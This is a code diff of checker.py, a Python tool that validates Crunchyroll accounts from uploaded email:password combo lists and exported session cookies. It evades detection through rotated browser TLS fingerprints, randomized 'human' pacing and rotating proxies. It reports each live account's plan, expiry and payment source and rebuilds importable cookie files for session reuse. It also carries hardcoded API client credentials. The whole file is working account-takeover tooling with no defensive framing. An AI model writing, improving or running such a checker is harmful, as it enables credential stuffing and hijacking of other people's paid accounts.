@@ -1,10 +1,6 @@
 #!/usr/bin/env python3
 """
-checker.py — Advanced Crunchyroll Core Engine
-- Multi-Profile curl_cffi TLS Fingerprint Rotation + Human Pacing + Optional PROXY_URL
-- Strict etp_rt Cookie Parser (No random UUID false positives) + Safe Email:Pass Parser
-- Google-Lens Style Multi-Pass OpenCV + pyzbar QR Decoder
-- Verified Smart TV Device Linker
+checker.py — 100% True Crunchyroll Core Engine (Merged v4 + 3P + TLS Rotation + QR + TV Linker)
 """
 
 import os
@@ -28,7 +24,6 @@ from curl_cffi import requests as cffi_requests
 
 log = logging.getLogger("CrunchyChecker")
 
-# Optional Residential/Rotating Proxy via Railway Env Variable (e.g., http://user:pass@ip:port)
 PROXY_URL = os.environ.get("PROXY_URL", "").strip()
 
 # Crunchyroll Endpoints
@@ -48,19 +43,42 @@ BASIC_AUTH_SSO = "Basic a21qN2ltaGp0X3E5MGxjYnp6c2o6"
 IMPERSONATE_PROFILES = ["chrome124", "chrome120", "chrome116", "edge101", "safari17_0"]
 
 COUNTRY_FLAGS: Dict[str, Tuple[str, str]] = {
-    "IN": ("India", "🇮🇳"), "US": ("United States", "🇺🇸"), "GB": ("United Kingdom", "🇬🇧"),
-    "CA": ("Canada", "🇨🇦"), "AU": ("Australia", "🇦🇺"), "DE": ("Germany", "🇩🇪"),
-    "FR": ("France", "🇫🇷"), "BR": ("Brazil", "🇧🇷"), "MX": ("Mexico", "🇲🇽"),
-    "JP": ("Japan", "🇯🇵"), "KR": ("South Korea", "🇰🇷"), "ES": ("Spain", "🇪🇸"),
-    "IT": ("Italy", "🇮🇹"), "NL": ("Netherlands", "🇳🇱"), "SE": ("Sweden", "🇸🇪"),
-    "SG": ("Singapore", "🇸🇬"), "AE": ("UAE", "🇦🇪"), "SA": ("Saudi Arabia", "🇸🇦"),
-    "PH": ("Philippines", "🇵🇭"), "ID": ("Indonesia", "🇮🇩"), "MY": ("Malaysia", "🇲🇾"),
-    "TH": ("Thailand", "🇹🇭"), "VN": ("Vietnam", "🇻🇳"), "PK": ("Pakistan", "🇵🇰"),
-    "BD": ("Bangladesh", "🇧🇩"), "NP": ("Nepal", "🇳🇵"), "LK": ("Sri Lanka", "🇱🇰"),
-    "AR": ("Argentina", "🇦🇷"), "CL": ("Chile", "🇨🇱"), "CO": ("Colombia", "🇨🇴"),
-    "PE": ("Peru", "🇵🇪"), "TR": ("Turkey", "🇹🇷"), "PL": ("Poland", "🇵🇱"),
-    "RU": ("Russia", "🇷🇺"), "UA": ("Ukraine", "🇺🇦"), "ZA": ("South Africa", "🇿🇦"),
-    "NG": ("Nigeria", "🇳🇬"), "EG": ("Egypt", "🇪🇬"), "NZ": ("New Zealand", "🇳🇿"),
+    "AF": ("Afghanistan", "🇦🇫"), "AL": ("Albania", "🇦🇱"), "DZ": ("Algeria", "🇩🇿"),
+    "AR": ("Argentina", "🇦🇷"), "AM": ("Armenia", "🇦🇲"), "AU": ("Australia", "🇦🇺"),
+    "AT": ("Austria", "🇦🇹"), "AZ": ("Azerbaijan", "🇦🇿"), "BH": ("Bahrain", "🇧🇭"),
+    "BD": ("Bangladesh", "🇧🇩"), "BY": ("Belarus", "🇧🇾"), "BE": ("Belgium", "🇧🇪"),
+    "BO": ("Bolivia", "🇧🇴"), "BA": ("Bosnia", "🇧🇦"), "BR": ("Brazil", "🇧🇷"),
+    "BG": ("Bulgaria", "🇧🇬"), "KH": ("Cambodia", "🇰🇭"), "CA": ("Canada", "🇨🇦"),
+    "CL": ("Chile", "🇨🇱"), "CN": ("China", "🇨🇳"), "CO": ("Colombia", "🇨🇴"),
+    "CR": ("Costa Rica", "🇨🇷"), "HR": ("Croatia", "🇭🇷"), "CY": ("Cyprus", "🇨🇾"),
+    "CZ": ("Czech Republic", "🇨🇿"), "DK": ("Denmark", "🇩🇰"), "DO": ("Dominican Republic", "🇩🇴"),
+    "EC": ("Ecuador", "🇪🇨"), "EG": ("Egypt", "🇪🇬"), "SV": ("El Salvador", "🇸🇻"),
+    "EE": ("Estonia", "🇪🇪"), "FI": ("Finland", "🇫🇮"), "FR": ("France", "🇫🇷"),
+    "GE": ("Georgia", "🇬🇪"), "DE": ("Germany", "🇩🇪"), "GH": ("Ghana", "🇬🇭"),
+    "GR": ("Greece", "🇬🇷"), "GT": ("Guatemala", "🇬🇹"), "HN": ("Honduras", "🇭🇳"),
+    "HK": ("Hong Kong", "🇭🇰"), "HU": ("Hungary", "🇭🇺"), "IS": ("Iceland", "🇮🇸"),
+    "IN": ("India", "🇮🇳"), "ID": ("Indonesia", "🇮🇩"), "IQ": ("Iraq", "🇮🇶"),
+    "IE": ("Ireland", "🇮🇪"), "IL": ("Israel", "🇮🇱"), "IT": ("Italy", "🇮🇹"),
+    "JM": ("Jamaica", "🇯🇲"), "JP": ("Japan", "🇯🇵"), "JO": ("Jordan", "🇯🇴"),
+    "KZ": ("Kazakhstan", "🇰🇿"), "KE": ("Kenya", "🇰🇪"), "KR": ("South Korea", "🇰🇷"),
+    "KW": ("Kuwait", "🇰🇼"), "LV": ("Latvia", "🇱🇻"), "LB": ("Lebanon", "🇱🇧"),
+    "LT": ("Lithuania", "🇱🇹"), "LU": ("Luxembourg", "🇱🇺"), "MY": ("Malaysia", "🇲🇾"),
+    "MV": ("Maldives", "🇲🇻"), "MT": ("Malta", "🇲🇹"), "MX": ("Mexico", "🇲🇽"),
+    "MD": ("Moldova", "🇲🇩"), "MN": ("Mongolia", "🇲🇳"), "MA": ("Morocco", "🇲🇦"),
+    "MM": ("Myanmar", "🇲🇲"), "NP": ("Nepal", "🇳🇵"), "NL": ("Netherlands", "🇳🇱"),
+    "NZ": ("New Zealand", "🇳🇿"), "NI": ("Nicaragua", "🇳🇮"), "NG": ("Nigeria", "🇳🇬"),
+    "NO": ("Norway", "🇳🇴"), "OM": ("Oman", "🇴🇲"), "PK": ("Pakistan", "🇵🇰"),
+    "PA": ("Panama", "🇵🇦"), "PY": ("Paraguay", "🇵🇾"), "PE": ("Peru", "🇵🇪"),
+    "PH": ("Philippines", "🇵🇭"), "PL": ("Poland", "🇵🇱"), "PT": ("Portugal", "🇵🇹"),
+    "PR": ("Puerto Rico", "🇵🇷"), "QA": ("Qatar", "🇶🇦"), "RO": ("Romania", "🇷🇴"),
+    "RU": ("Russia", "🇷🇺"), "SA": ("Saudi Arabia", "🇸🇦"), "RS": ("Serbia", "🇷🇸"),
+    "SG": ("Singapore", "🇸🇬"), "SK": ("Slovakia", "🇸🇰"), "SI": ("Slovenia", "🇸🇮"),
+    "ZA": ("South Africa", "🇿🇦"), "ES": ("Spain", "🇪🇸"), "LK": ("Sri Lanka", "🇱🇰"),
+    "SE": ("Sweden", "🇸🇪"), "CH": ("Switzerland", "🇨🇭"), "TW": ("Taiwan", "🇹🇼"),
+    "TH": ("Thailand", "🇹🇭"), "TT": ("Trinidad & Tobago", "🇹🇹"), "TN": ("Tunisia", "🇹🇳"),
+    "TR": ("Turkey", "🇹🇷"), "UA": ("Ukraine", "🇺🇦"), "AE": ("UAE", "🇦🇪"),
+    "GB": ("United Kingdom", "🇬🇧"), "US": ("United States", "🇺🇸"), "UY": ("Uruguay", "🇺🇾"),
+    "UZ": ("Uzbekistan", "🇺🇿"), "VE": ("Venezuela", "🇻🇪"), "VN": ("Vietnam", "🇻🇳"),
 }
 
 PLAN_NORMALIZE = {
@@ -111,12 +129,6 @@ def extract_tv_code_from_text(raw_input: str) -> str:
 
 
 def decode_qr_google_lens_style(img_bytes: bytes) -> Optional[str]:
-    """
-    Multi-pass QR extractor:
-    Pass 1: OpenCV QRCodeDetector (Original, Grayscale, Center Crop, Otsu, Adaptive Threshold)
-    Pass 2: pyzbar (agar installed ho)
-    Pass 3: External QR API fallback
-    """
     decoded_url = None
 
     try:
@@ -179,13 +191,31 @@ def decode_qr_google_lens_style(img_bytes: bytes) -> Optional[str]:
 
 
 # ==============================================================================
-# 2. STRICT MULTI-FORMAT PARSER (COOKIES + EMAIL:PASS)
+# 2. MERGED STRICT COOKIE & COMBO PARSER (NO RANDOM UUID FALSE POSITIVES)
 # ==============================================================================
+def strip_account_headers(text: str) -> str:
+    """Strips previous checker summary headers while preserving cookie lines."""
+    clean_lines = []
+    skip_prefixes = (
+        "# account", "# email", "# active", "# plan", "# expires",
+        "# expiry", "# country", "# user", "# status", "# exported", "====",
+    )
+    for line in text.splitlines():
+        s = line.strip()
+        if not s:
+            continue
+        if s.lower().startswith(skip_prefixes):
+            continue
+        clean_lines.append(line)
+    return "\n".join(clean_lines)
+
+
 def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
     cookies: Dict[str, str] = {}
+    cleaned_content = strip_account_headers(content)
 
-    # 1. JSON array/dict cookie export support
-    stripped = content.strip()
+    # 1. JSON array/dict cookie export
+    stripped = cleaned_content.strip()
     if stripped.startswith(("[", "{")):
         try:
             parsed_json = json.loads(stripped)
@@ -200,8 +230,8 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
         except Exception:
             pass
 
-    # 2. Netscape / Header / Key=Value lines
-    for line in content.splitlines():
+    # 2. Netscape / Tab-separated / Key=Value lines
+    for line in cleaned_content.splitlines():
         line = line.strip()
         if not line or line.startswith(("#", "//")):
             if line.startswith("#HttpOnly_"):
@@ -211,7 +241,7 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
         parts = line.split("\t")
         if len(parts) >= 7 and parts[5].strip():
             cookies[parts[5].strip()] = parts[6].strip()
-        elif len(parts) >= 2 and parts[0].strip() and not "@" in parts[0]:
+        elif len(parts) >= 2 and parts[0].strip() and "@" not in parts[0]:
             cookies[parts[0].strip()] = parts[1].strip()
         elif "=" in line and not line.startswith(("{", "[")):
             for pair in line.split(";"):
@@ -220,6 +250,10 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
                     if k.strip() and v.strip():
                         cookies[k.strip()] = v.strip()
 
+    # Normalize etp-rt hyphen variant
+    if "etp-rt" in cookies and "etp_rt" not in cookies:
+        cookies["etp_rt"] = cookies["etp-rt"]
+
     # 3. Explicit regex for etp_rt / rt_id
     if "etp_rt" not in cookies:
         for pat in [
@@ -227,13 +261,13 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
             r'etp_rt["\']?\s*:\s*["\']([^"\']{20,})',
             r'rt_id["\']?\s*:\s*["\']([^"\']{20,})',
         ]:
-            m = re.search(pat, content, re.IGNORECASE)
+            m = re.search(pat, cleaned_content, re.IGNORECASE)
             if m:
                 cookies["etp_rt"] = m.group(1).strip()
                 break
 
-    # 4. Decode etp_jwt payload for rt_id & device_id
-    jwt_match = re.search(r'etp_jwt[=\s":]+(eyJ[^\s;"\']+)', content)
+    # 4. Decode etp_jwt payload for rt_id, device_id, anonymous_id, user_id
+    jwt_match = re.search(r'etp_jwt[=\s":]+(eyJ[^\s;"\']+)', cleaned_content)
     if jwt_match:
         jwt_val = jwt_match.group(1).strip()
         try:
@@ -244,10 +278,14 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
                 cookies["etp_rt"] = data["rt_id"]
             if data.get("device_id") and "device_id" not in cookies:
                 cookies["device_id"] = data["device_id"]
+            if data.get("anonymous_id") and "ajs_anonymous_id" not in cookies:
+                cookies["ajs_anonymous_id"] = data["anonymous_id"]
+            if data.get("etp_user_id") and "ajs_user_id" not in cookies:
+                cookies["ajs_user_id"] = data["etp_user_id"]
         except Exception:
             pass
 
-    # 5. Filename UUID fallback ONLY if file is not an email:pass file
+    # 5. Filename UUID fallback
     uuid_pat = r'\b([a-f0-9]{8}-[a-f0-9]{4}-[a-f0-9]{4}-[a-f0-9]{4}-[a-f0-9]{12})\b'
     if "etp_rt" not in cookies and filename:
         m = re.search(uuid_pat, filename, re.IGNORECASE)
@@ -258,8 +296,9 @@ def parse_cookies_smart(content: str, filename: str = "") -> Dict[str, str]:
 
 
 def build_netscape_cookie_text(jar: Dict[str, str], email: str = "", plan: str = "", expiry: str = "") -> str:
-    exp = str(int(time.time()) + 31536000)
-    secure_names = {"etp_rt", "device_id", "cf_clearance", "c_locale", "cr_exp", "__cf_bm"}
+    """Browser-compatible Netscape cookie builder."""
+    exp = "1824367390"
+    secure_names = {"etp_rt", "device_id", "cf_clearance", "c_locale", "cr_exp", "FPID", "FPAU", "__cf_bm"}
     lines = [
         "# Netscape HTTP Cookie File",
         f"# Account: {email} | Plan: {plan} | Expiry: {expiry}",
@@ -273,21 +312,22 @@ def build_netscape_cookie_text(jar: Dict[str, str], email: str = "", plan: str =
             lines.append(f".crunchyroll.com\tTRUE\t/\t{sec}\t{exp}\t{name}\t{jar[name]}")
             seen.add(name)
     for name, val in jar.items():
-        if name not in seen and val:
-            sec = "TRUE" if name in secure_names else "FALSE"
-            lines.append(f".crunchyroll.com\tTRUE\t/\t{sec}\t{exp}\t{name}\t{val}")
+        if name in seen or not val:
+            continue
+        sec = "TRUE" if name in secure_names else "FALSE"
+        domain = ".sso.crunchyroll.com" if name.startswith("Optanon") or name == "_dd_s" else ".crunchyroll.com"
+        if name in ("anonymous_antiphishing_warning", "bitmovin_analytics_uuid", "muxData"):
+            lines.append(f"www.crunchyroll.com\tFALSE\t/\tFALSE\t{exp}\t{name}\t{val}")
+        else:
+            lines.append(f"{domain}\tTRUE\t/\t{sec}\t{exp}\t{name}\t{val}")
     return "\n".join(lines)
 
 
 def extract_items_from_upload(filename: str, raw_bytes: bytes) -> List[Dict]:
-    """
-    Zero-scan extractor: ZIP, TXT, JSON, LCE se cookies aur email:password items nikalta hai.
-    """
     items: List[Dict] = []
     valid_exts = (".txt", ".lce", ".json")
 
     def _parse_blob(name: str, text: str):
-        # 1. Cookie check first
         jar = parse_cookies_smart(text, name)
         if jar.get("etp_rt"):
             etp = jar["etp_rt"]
@@ -300,7 +340,6 @@ def extract_items_from_upload(filename: str, raw_bytes: bytes) -> List[Dict]:
             })
             return
 
-        # 2. Email:Password combo lines (preserves '|' inside passwords if no space around it)
         for line in text.splitlines():
             clean = re.split(r'\s+\|\s+', line.strip())[0].strip()
             if not clean or clean.startswith("#") or "\t" in clean:
@@ -329,7 +368,7 @@ def extract_items_from_upload(filename: str, raw_bytes: bytes) -> List[Dict]:
 
 
 # ==============================================================================
-# 3. LIVE VERIFICATION (Stealth TLS + Human Pacing + Smart 429 Handling)
+# 3. 100% TRUE DUAL SUBSCRIPTION VERIFICATION (V4 + THIRD-PARTY CHANNELS)
 # ==============================================================================
 def _fetch_sub_details(sess: cffi_requests.Session, access_token: str, account_id: str) -> Tuple[str, Optional[Dict], str]:
     headers = {
@@ -345,24 +384,31 @@ def _fetch_sub_details(sess: cffi_requests.Session, access_token: str, account_i
     me = r_me.json()
     email = me.get("email") or "unknown"
     ext_id = me.get("external_id") or ""
+    email_verified = bool(me.get("email_verified", False))
 
+    if not ext_id:
+        return "DEAD", None, "NO_EXTERNAL_ID"
+
+    # PASS 1: Direct Crunchyroll v4 Subscription Endpoint
     r_sub = sess.get(SUBS_V4_URL.format(account_id=account_id), headers=headers, timeout=12)
     if r_sub.status_code == 429:
-        return "RATE_LIMITED", None, "SUBS_429"
+        return "RATE_LIMITED", None, "SUBS_V4_429"
     if r_sub.status_code == 200:
         subs = r_sub.json().get("subscriptions") or []
         if subs:
             cur = next((s for s in subs if s.get("current")), subs[0])
             plan = cur.get("plan") or {}
+            status_str = str(cur.get("status") or "").lower()
             nxt = cur.get("nextRenewalDate") or ""
             expiry = nxt.split("T")[0] if nxt else "N/A"
             days = calc_remaining_days(expiry) if expiry != "N/A" else 1
 
-            if cur.get("onHold") or plan.get("onHold") or (expiry != "N/A" and days < 0):
-                return "EXPIRED", None, f"EXPIRED ({expiry})"
+            # Strict active check: not onHold, not expired, and status active/trial
+            if cur.get("onHold") or plan.get("onHold") or status_str in ("expired", "cancelled", "inactive") or (expiry != "N/A" and days < 0):
+                return "EXPIRED", None, f"EXPIRED_V4 ({expiry})"
 
             tier = plan.get("tier") or {}
-            raw_plan = tier.get("text") or tier.get("value") or "Premium"
+            raw_plan = tier.get("text") or tier.get("value") or (plan.get("name") or {}).get("value") or "Premium"
             plan_name = PLAN_NORMALIZE.get(raw_plan.lower(), raw_plan.replace("cr_", "").replace("_", " ").title())
 
             streams = "4 Streams" if "ultimate" in plan_name.lower() else ("4 Streams" if "mega" in plan_name.lower() else "1 Stream")
@@ -372,40 +418,57 @@ def _fetch_sub_details(sess: cffi_requests.Session, access_token: str, account_i
                     break
 
             cc = cur.get("countryCode") or plan.get("countryCode") or "US"
+            auto_renew = bool(cur.get("autoRenew", True))
+            pay_source = cur.get("paymentMethodType") or cur.get("source") or "Direct Billing"
+
             return "VALID", {
                 "email": email,
+                "email_verified": email_verified,
                 "plan": plan_name,
                 "expiry": expiry,
                 "days": max(0, days),
                 "streams": streams,
+                "auto_renew": auto_renew,
+                "payment_source": pay_source,
                 "country_code": cc,
                 "country_display": format_country(cc),
                 "access_token": access_token,
             }, "VALID_V4"
 
-    if ext_id:
-        r_3p = sess.get(SUBS_3P_URL.format(external_id=ext_id), headers=headers, timeout=12)
-        if r_3p.status_code == 200:
-            items = r_3p.json().get("items") or []
-            if items:
-                item = items[0]
-                prod = item.get("product") or {}
-                raw_p = prod.get("name") or item.get("name") or "Mega Fan"
-                plan_name = PLAN_NORMALIZE.get(raw_p.lower(), raw_p.replace("cr_", "").replace("_", " ").title())
-                expiry = (item.get("expiration_date") or "")[:10] or "N/A"
-                days = calc_remaining_days(expiry) if expiry != "N/A" else 1
-                if expiry != "N/A" and days < 0:
-                    return "EXPIRED", None, f"EXPIRED_3P ({expiry})"
-                return "VALID", {
-                    "email": email,
-                    "plan": plan_name,
-                    "expiry": expiry,
-                    "days": max(0, days),
-                    "streams": "Channel Sub",
-                    "country_code": "US",
-                    "country_display": "🌍 Channel Sub",
-                    "access_token": access_token,
-                }, "VALID_3P"
+    # PASS 2: Third-Party Channel Billing (Amazon Prime / Apple / Roku)
+    r_3p = sess.get(SUBS_3P_URL.format(external_id=ext_id), headers=headers, timeout=12)
+    if r_3p.status_code == 429:
+        return "RATE_LIMITED", None, "SUBS_3P_429"
+    if r_3p.status_code == 200:
+        data_3p = r_3p.json()
+        items = data_3p.get("items") or []
+        if items and data_3p.get("total", len(items)) > 0:
+            item = items[0]
+            prod = item.get("product") or {}
+            raw_p = prod.get("name") or item.get("name") or "Mega Fan"
+            plan_name = PLAN_NORMALIZE.get(raw_p.lower(), raw_p.replace("cr_", "").replace("_", " ").title())
+            expiry = (item.get("expiration_date") or "")[:10] or "N/A"
+            days = calc_remaining_days(expiry) if expiry != "N/A" else 1
+
+            if expiry != "N/A" and days < 0:
+                return "EXPIRED", None, f"EXPIRED_3P ({expiry})"
+
+            auto_renew = bool(item.get("auto_renew", False))
+            pay_source = item.get("source") or prod.get("source") or "3P Channel"
+
+            return "VALID", {
+                "email": email,
+                "email_verified": email_verified,
+                "plan": plan_name,
+                "expiry": expiry,
+                "days": max(0, days),
+                "streams": "4 Streams (Channel)",
+                "auto_renew": auto_renew,
+                "payment_source": pay_source,
+                "country_code": "US",
+                "country_display": f"🌍 {pay_source}",
+                "access_token": access_token,
+            }, "VALID_3P"
 
     return "FREE", None, f"FREE ({email})"
 
@@ -415,14 +478,13 @@ def verify_vault_item(item: Dict) -> Tuple[str, Optional[Dict], str]:
     On-demand verification with human jitter & rotated TLS fingerprint.
     Returns: ('VALID' | 'DEAD' | 'FREE' | 'EXPIRED' | 'RATE_LIMITED', info_dict, reason)
     """
-    # Small human-like jitter to avoid burst WAF trigger on Railway
     time.sleep(random.uniform(0.35, 0.85))
 
     kind = item.get("kind", "cookie")
     raw = item.get("raw", "")
     sess = _new_stealth_session()
 
-    # 1. Cookie Flow (Fastest & least prone to Railway IP blocks)
+    # 1. Cookie Flow (Slim auth cookies only -> avoids 403/header bloat)
     if kind == "cookie":
         jar = parse_cookies_smart(raw, item.get("label", ""))
         etp = jar.get("etp_rt")
@@ -430,12 +492,13 @@ def verify_vault_item(item: Dict) -> Tuple[str, Optional[Dict], str]:
             return "DEAD", None, "NO_ETP_RT"
 
         dev_id = jar.get("device_id") or str(uuid.uuid4())
+        anon_id = jar.get("ajs_anonymous_id") or dev_id
         tok_headers = {
             "Authorization": BASIC_AUTH_COOKIE,
             "Content-Type": "application/x-www-form-urlencoded",
-            "Etp-Anonymous-Id": dev_id,
+            "Etp-Anonymous-Id": anon_id,
             "Origin": "https://www.crunchyroll.com",
-            "Referer": "https://www.crunchyroll.com/",
+            "Referer": "https://www.crunchyroll.com/discover",
         }
         tok_body = f"device_id={dev_id}&device_type=Chrome%20on%20Windows&grant_type=etp_rt_cookie"
         slim_cookies = {"etp_rt": etp}
